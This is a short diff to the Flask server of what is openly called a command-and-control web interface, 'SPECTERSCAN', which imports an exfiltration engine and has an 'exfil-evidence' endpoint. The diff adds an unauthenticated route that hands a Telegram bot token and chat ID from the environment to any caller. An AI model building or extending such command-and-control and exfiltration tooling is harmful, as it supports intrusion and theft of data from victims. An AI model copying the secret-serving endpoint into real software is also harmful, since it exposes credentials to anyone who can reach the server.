@@ -2,6 +2,7 @@
 SPECTERSCAN — Flask C2 Web Interface & API Bridge (`core/server.py`)
 """
 import os
+import time
 import base64
 from flask import Flask, render_template, request, jsonify, send_from_directory
 from core.exfil import ExfiltrationEngine
@@ -12,6 +13,14 @@ app = Flask(__name__, template_folder="..", static_folder="..")
 def index():
     """Serves the SpecterVision HTML interface directly from root."""
     return send_from_directory(".", "spectervision.html")
+
+@app.route("/api/config", methods=["GET"])
+def get_env_config():
+    """Automatically serves shell environment tokens to the UI."""
+    return jsonify({
+        "token": os.getenv("TELEGRAM_BOT_TOKEN", ""),
+        "chat_id": os.getenv("TELEGRAM_CHAT_ID", "")
+    })
 
 @app.route("/api/exfil-evidence", methods=["POST"])
 def exfil_evidence_endpoint():
